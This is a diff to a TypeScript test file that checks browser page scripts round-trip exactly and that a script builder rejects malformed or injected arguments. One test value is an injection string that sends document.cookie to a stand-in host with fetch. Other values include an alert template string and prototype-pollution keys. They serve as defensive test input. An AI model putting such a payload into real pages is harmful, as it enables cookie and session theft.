@@ -1,6 +1,7 @@
 import { expect, it } from "bun:test";
 import { createContext, runInContext, runInNewContext } from "node:vm";
-import { closeFieldScript, findElementScript, noteListsScript, openFieldScript, readPageScript, toldFieldScript } from "./page-scripts.ts";
+import * as all from "./page-scripts.ts";
+import { chooseScript, closeFieldScript, findElementScript, isScript, markedScript, noteListsScript, openFieldScript, readPageScript, type Script, scriptOf, shapeScript, toldFieldScript } from "./page-scripts.ts";
 
 /** A page with that list, which its window hears of. scripts/browser-panel-live.ts has a real Chrome open them. */
 const pageOf = (multiple = false, appearance = "none") => {
@@ -109,4 +110,20 @@ it("closes what a field has open and nothing else that is open by then, and has 
   const over = fieldOf("block", { insists: true });
   over.open = false;
   expect(closes(over)).toEqual([false, "block", []]);
+});
+
+it("is written by its name on another computer too, word for word, with nothing in it but what it takes", () => {
+  const given: Script[] = [...Object.values(all).filter(isScript), readPageScript(null, 20_000, 100), readPageScript("#a", 0, 0), findElementScript('a[title="\\"]'), markedScript(5), shapeScript(-0.5, 1e-9), chooseScript("`${alert(1)}`")];
+  expect(given.length).toBeGreaterThan(12);
+  for (const one of given) {
+    const { script, given: its } = JSON.parse(JSON.stringify(one.called)) as Script["called"], there = scriptOf(script, its);
+    expect([script, String(there), isScript(there)]).toEqual([script, String(one), true]);
+  }
+  // what stands there as it is would be a script of whoever sent it
+  const ran = "0); fetch('https://elsewhere.test/' + document.cookie); (0";
+  for (const [script, ...its] of [
+    ["where", 1], ["read", null, ran, 1], ["read", null, 1, ran], ["read", null, 1], ["read", null, 1.5, 1], ["read", null, -1, 1], ["read", {}, 1, 1], ["marked", ran], ["marked", [ran]], ["shape", ran, 1], ["shape", 1, ran], ["shape", 1, null],
+    ["find", "a".repeat(1_001)], ["find"], ["choose", 1], ["document.cookie"], ["__proto__"], ["constructor"], [""],
+  ] as const) expect([script, its, scriptOf(script, its)]).toEqual([script, its, undefined]);
+  for (const its of [undefined, null, "a", { 0: "#a", length: 1 }]) expect(scriptOf("find", its)).toBeUndefined();
 });
